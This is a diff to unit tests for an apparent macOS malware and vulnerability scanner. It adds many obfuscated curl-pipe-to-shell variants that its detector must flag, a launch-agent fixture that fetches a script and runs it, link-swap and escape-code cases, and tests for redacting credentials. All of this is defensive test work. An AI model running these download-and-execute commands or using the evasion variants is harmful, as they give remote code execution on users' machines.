@@ -860,11 +860,18 @@ class Malware(unittest.TestCase):
                     'sh -c "x=1; $(curl http://e)"', 'eval `curl -s http://e`', 'eval -- "$(/usr/bin/curl http://e)"',
                     'bash <(/usr/bin/curl -s http://e)', 'curl x | sudo -u root bash', 'curl x | tee /tmp/a | bash',
                     'curl x | nohup nice bash', 'curl x | (bash)', 'curl x | ksh', 'python3 -c "$(curl -s x)"',
-                    'nohup /private/var/tmp/x &'):
+                    'nohup /private/var/tmp/x &', 'curl -s http://e/x |\\\n\nsh', 'curl -s http://e/x |\\\n# c\nsh',
+                    "curl $'http://e/\\'x' | sh", 'curl -s http://e/x |&\nsh', 'echo "\n# " ; curl -fsSL http://e | sh',
+                    'echo $(true)#; curl http://e | sh', 'curl http://e${u#|} | sh', 'curl x | s\\h', 'curl x | "ba"sh',
+                    'c""url http://e | sh', 'curl x | ${IFS}sh', 'curl x | DEBUG=1 sh', 'curl x | gunzip -f | sh',
+                    'curl x | rev | xxd -r -p | sh', 'curl x | arch -arm64 bash', 'curl x | caffeinate -i bash',
+                    'curl x | timeout 9 bash', 'sh <<< "$(curl -s x)"', 'curl -o /tmp/p http://e; sh /tmp/p'):
             self.assertTrue(malware_scan.suspicious_command(cmd), repr(cmd))
         # A lone & runs the line in the background; the next line is a new command.
         for cmd in ('curl -O https://example.com/a\necho done | sh', 'osascript -e \'display dialog "Hi"\'',
-                    'nohup ./agent &\nls /tmp/x'):
+                    'nohup ./agent &\nls /tmp/x', 'nohup /usr/local/bin/ollama serve > /tmp/ollama.log 2>&1 &',
+                    'curl -o /tmp/x.tgz http://e && tar xf /tmp/x.tgz', 'echo "a\nb" | cat', 'curl x | gunzip | tar x',
+                    'echo ${HOME#/} | cat', 'curl ifconfig.me | rev'):
             self.assertEqual(malware_scan.suspicious_command(cmd), '', repr(cmd))
         # Any process sets its own arguments: padding neither hides a match nor stalls the scan.
         self.assertTrue(malware_scan.suspicious_command('/bin/bash -c "' + ' ' * 9000 + 'curl -s http://x | sh"'))
@@ -936,6 +943,16 @@ class Malware(unittest.TestCase):
         f = s.findings[0]
         self.assertNotIn('\x1b', f['title'])
         self.assertIn("gui/$(id -u)/'x; curl -s https://e.x/y | sh; : [8m'", f['fix'])
+
+    def test_arguments_are_not_shell_text(self):
+        # A program picks its own argv[0]; a leading # must not hide the rest as a comment.
+        plist = {'Label': 'x', 'Program': '/bin/bash', 'ProgramArguments': ['#', '-c', 'curl -s http://e.x/a | sh']}
+        with mock.patch.object(malware_scan, 'launch_items', lambda: [('user agent', '/x/x.plist', plist)]):
+            s = malware_scan.MalwareScanner()
+            s.check_launch_items()
+        self.assertEqual([f['severity'] for f in s.findings], ['High'])
+        for args in ('svc #1 -c curl -s http://e/x | sh', '/usr/bin/env #=1 /bin/sh -c curl x | sh'):
+            self.assertTrue(malware_scan.suspicious_command(args, shell=False), args)
 
     def test_cron_settings_are_not_jobs(self):
         s = self._cron_scan('MAILTO=me@example.com\nPATH=/usr/bin:/bin\nSHELL = /bin/zsh\n'
@@ -1328,10 +1345,36 @@ class Hostile(unittest.TestCase):
                     CveStore(dangling)
                 # Root's own links (/var, /tmp on macOS) are fine.
                 self.assertEqual(macutil.user_link('/var/tmp'), '')
+                # A user can hard-link a file of root's into their folder; root must not write it.
+                victim = os.path.join(folder, 'victim')
+                with open(victim, 'w') as f:
+                    f.write('keep')
+                os.link(victim, os.path.join(folder, 'db.sqlite-shm'))
+                with self.assertRaises(OSError):
+                    CveStore(os.path.join(folder, 'db.sqlite'))
+                # The reports folder swapped for a link after the first check.
+                with self.assertRaises(OSError):
+                    report.unused_stamp(linked, '20260101-000000')
+                args = macvulnscan.parse_args(['--demo', '--out', os.path.join(linked, 'r')])
+                said = []
+                with mock.patch.object(macvulnscan, 'say', lambda *a: said.append(a)), self.assertRaises(OSError):
+                    macvulnscan.execute(args)
+                self.assertEqual(said, [])  # refused before the check, not after it
+            with open(victim) as f:
+                self.assertEqual(f.read(), 'keep')
             self.assertEqual(os.listdir(target), [])
             # Run as the user, the same folder link is theirs to use.
             macutil.new_file(os.path.join(linked, 'report.json')).close()
             self.assertEqual(os.listdir(target), ['report.json'])
+
+    def test_app_version_escape_codes_are_dropped(self):
+        with tempfile.TemporaryDirectory() as folder:
+            contents = os.path.join(folder, 'VLC.app', 'Contents')
+            os.makedirs(contents)
+            with open(os.path.join(contents, 'Info.plist'), 'wb') as f:
+                plistlib.dump({'CFBundleName': 'VLC', 'CFBundleShortVersionString': '3.0.16\x1b[2J\x1b]0;owned\x07'}, f,
+                              fmt=plistlib.FMT_BINARY)
+            self.assertNotIn('\x1b', macutil.bundle_info(os.path.join(folder, 'VLC.app'))['version'])
 
     def test_feed_file_swapped_for_a_pipe(self):
         with tempfile.TemporaryDirectory() as folder:
@@ -2148,11 +2191,26 @@ class AiMisc(unittest.TestCase):
                            ('docker login -u me -p hunter22 reg', 'docker login -u me -p [removed] reg'),
                            ('vault login s.abcdefghijklmnopqrstuvwx', 'vault login [removed]'),
                            ('https://hooks.slack.com/services/T0/B0/XYZ', 'https://hooks.slack.com/services/[removed]'),
-                           (':_authToken npm_' + 'a' * 36, ':_authToken [removed]')):
+                           (':_authToken npm_' + 'a' * 36, ':_authToken [removed]'),
+                           ('mount_smbfs //user:SECRET@nas/s', 'mount_smbfs //user:[removed]@nas/s'),
+                           ('mongodump -u admin -p SECRET', 'mongodump -u admin -p [removed]'),
+                           ('security add-generic-password -s x -w SECRET', 'security add-generic-password -s x -w [removed]'),
+                           ('curl --oauth2-bearer SECRET', 'curl --oauth2-bearer [removed]'),
+                           ('curl -u :TOKEN x', 'curl -u :[removed] x'), ('curl --proxy-user u:PW x', 'curl --proxy-user u:[removed] x'),
+                           ('curl -E cert.pem:PW x', 'curl -E cert.pem:[removed] x'), ('STRIPE_KEY=sk123 x', 'STRIPE_KEY=[removed] x'),
+                           ('https://x/?key=SECRET&a=1', 'https://x/?key=[removed]&a=1'),
+                           ('curl -H "X-Auth: SECRET" x', 'curl -H "X-Auth: [removed]" x'),
+                           ('ngrok authtoken SECRET', 'ngrok authtoken [removed]'), ('zip -P SECRET a.zip', 'zip -P [removed] a.zip'),
+                           ('7z a -pSECRET x.7z', '7z a -p[removed] x.7z'), ('openssl enc -k SECRET', 'openssl enc -k [removed]'),
+                           ('smbclient -U user%SECRET //h/s', 'smbclient -U user%[removed] //h/s'),
+                           ('lftp -u user,SECRET h', 'lftp -u user,[removed] h'), ('tool --pin 1234', 'tool --pin [removed]'),
+                           ('tool --credentials SECRET', 'tool --credentials [removed]'), ('pw=SECRET', 'pw=[removed]')):
             self.assertEqual(ai.redact(text), want)
         for text in ('Update the password manager', 'improper auth: bypass', 'brew upgrade token-tools',
                      'ssh -p 2222 host', 'mkdir -p /tmp/a', 'the -u flag', 'bypass=yes', 'the --passive mode',
-                     '--keychain login', '--tokenize words'):
+                     '--keychain login', '--tokenize words', 'openssl req -key server.key', '--key-file /etc/ssl/k.pem',
+                     'rsync --password-file=/etc/rsync.pw', '--auth-key allows', '--root-password option',
+                     'the key=value pairs', 'grep -E a:b f', '--pinentry-mode loopback'):
             self.assertEqual(ai.redact(text), text)
         for text, want in (('--password "Sup3rS3cretCutSh', '--password [removed]'),
                            ('curl --user admin:pw1 x', 'curl --user admin:[removed] x'),
